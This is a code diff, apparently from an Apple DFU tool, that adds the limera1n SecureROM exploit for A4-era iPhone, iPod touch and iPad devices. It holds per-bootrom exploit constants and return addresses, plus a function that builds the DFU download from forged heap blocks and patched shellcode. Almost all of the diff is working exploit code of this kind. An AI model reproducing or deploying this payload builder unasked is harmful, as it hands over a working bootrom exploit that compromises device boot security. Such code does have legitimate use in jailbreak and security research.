@@ -232,6 +232,15 @@ export const SHATTER_ADDRESS = 0x8402f198 + 1;
 /** How many bytes the SHAtter upload reads back. */
 export const SHATTER_UPLOAD = 0x2c000;
 
+/** The address limera1n's shellcode runs at (Thumb, so the low bit is set). */
+export const SHELLCODE_ADDRESS = 0x84000400 + 1;
+
+/** How many forged heap blocks limera1n's download starts with. */
+export const HEAP_BLOCKS = 16;
+
+/** The base of the placeholder table in the shellcode that is patched. */
+export const PLACEHOLDER_BASE = 0xbad00001;
+
 /** The chip of the iPhone 4, the iPod touch 4G and the iPad 1 — the A4. */
 export const IPHONE4_CPID = '8930';
 
@@ -261,20 +270,67 @@ export const MODELS: Readonly<Record<string, [string, string]>> = {
     N18AP: ['iPod touch (3rd generation)', '8922'],
 };
 
-/** One SecureROM build: the boot version and the chip it belongs to. */
+/** One SecureROM build: the boot version, the chip and the exploit's constants. */
 export interface Bootrom {
     /** The iBoot version, e.g. `574.4`. */
     readonly version: string;
     /** The chip id, e.g. `8930`. */
     readonly cpid: string;
+    /** Where limera1n's shellcode returns to in this SecureROM. */
+    readonly exploitLr: number;
+    /** The addresses and offsets limera1n's shellcode needs, in order. */
+    readonly constants: readonly number[];
 }
 
-/** The SecureROM builds the bench knows, newest first. */
+/**
+ * The SecureROM builds the bench knows, newest first.
+ *
+ * The constants are ipwndfu's, per SecureROM build: they are what the
+ * shellcode's own placeholder table is patched with before it is sent.
+ * A build with the wrong table is a different exploit, so they stay
+ * next to the version they belong to.
+ */
 export const BOOTROMS: readonly Bootrom[] = [
-    { version: '574.4', cpid: '8930' },
-    { version: '359.3', cpid: '8920' },
-    { version: '359.3.2', cpid: '8920' },
-    { version: '359.5', cpid: '8922' },
+    {
+        version: '574.4',
+        cpid: '8930',
+        exploitLr: 0x8403bf9c,
+        constants: [
+            0x84039800, 1024, 0x84dc, 0x8403c000, 0x4e8d, 0x690d, 0x8402e0e0, 0x90c9, 0x4c85, 0x84000000,
+            0x2c000, 0x8402dbcc, 0x3b95, 0x65786563, 0x7469, 0x5a5d, 0x7451, 0x68, 0x64, 0x412d, 0x46db,
+            0x47db,
+        ],
+    },
+    {
+        version: '359.3',
+        cpid: '8920',
+        exploitLr: 0x84033fa4,
+        constants: [
+            0x84031800, 1024, 0x83d4, 0x84034000, 0x43c9, 0x5ded, 0x84024820, 0x8e7d, 0x349d, 0x84000000,
+            0x24000, 0x84024228, 0x1ccd, 0x65786563, 0x1f79, 0x3969, 0x1fa1, 0x60, 0x50, 0x1fe5, 0x2655,
+            0x277b,
+        ],
+    },
+    {
+        version: '359.3.2',
+        cpid: '8920',
+        exploitLr: 0x84033fa4,
+        constants: [
+            0x84031800, 1024, 0x83dc, 0x84034000, 0x43d1, 0x5df5, 0x84024820, 0x8e85, 0x34a5, 0x84000000,
+            0x24000, 0x84024228, 0x1ccd, 0x65786563, 0x1f81, 0x3971, 0x1fa9, 0x60, 0x50, 0x1fed, 0x265d,
+            0x2783,
+        ],
+    },
+    {
+        version: '359.5',
+        cpid: '8922',
+        exploitLr: 0x84033f98,
+        constants: [
+            0x84031800, 1024, 0x8564, 0x84034000, 0x43b9, 0x5f75, 0x84024750, 0x901d, 0x36e5, 0x84000000,
+            0x24000, 0x84024158, 0x1a51, 0x65786563, 0x1f25, 0x39dd, 0x1f0d, 0x64, 0x60, 0x2113, 0x2665,
+            0x276d,
+        ],
+    },
 ];
 
 /** The SecureROM build of the iPhone 4 — the one SHAtter targets. */
@@ -544,6 +600,47 @@ export function buildShatterPayload(shellcode: Uint8Array): Uint8Array {
     payload.set(header, 0);
     payload.set(tags, header.length);
     payload.set(shellcode, header.length + tags.length);
+    return payload;
+}
+
+/**
+ * Builds limera1n's DFU download: 16 forged heap blocks, then the
+ * shellcode with its constant table patched.
+ *
+ * The shellcode ships with a placeholder table at its end
+ * (`0xBAD00001 + index`); the bootrom's own constants replace it here.
+ * A shellcode whose table is not the expected placeholders is refused:
+ * sending it would patch whatever those words are.
+ */
+export function buildPayload(shellcode: Uint8Array, bootrom: Bootrom): Uint8Array {
+    const constants = bootrom.constants;
+    const tail = 4 * constants.length;
+    if (shellcode.length < tail) {
+        throw new AppleDfuError('the limera1n shellcode is shorter than its constant table');
+    }
+    const head = shellcode.subarray(0, shellcode.length - tail);
+    const table = shellcode.subarray(shellcode.length - tail);
+    const tableView = new DataView(table.buffer, table.byteOffset, table.byteLength);
+    for (let index = 0; index < constants.length; index++) {
+        if (tableView.getUint32(index * 4, true) !== (PLACEHOLDER_BASE + index) >>> 0) {
+            throw new AppleDfuError('the limera1n shellcode does not carry the expected placeholders');
+        }
+    }
+
+    const payload = new Uint8Array(HEAP_BLOCKS * 64 + head.length + tail);
+    const view = new DataView(payload.buffer);
+    for (let block = 0; block < HEAP_BLOCKS; block++) {
+        const at = block * 64;
+        view.setUint32(at, 0x405, true);
+        view.setUint32(at + 4, 0x101, true);
+        view.setUint32(at + 8, SHELLCODE_ADDRESS, true);
+        view.setUint32(at + 12, bootrom.exploitLr, true);
+        payload.fill(0xcc, at + 16, at + 64);
+    }
+    payload.set(head, HEAP_BLOCKS * 64);
+    constants.forEach((constant, index) =>
+        view.setUint32(HEAP_BLOCKS * 64 + head.length + index * 4, constant, true),
+    );
     return payload;
 }
 
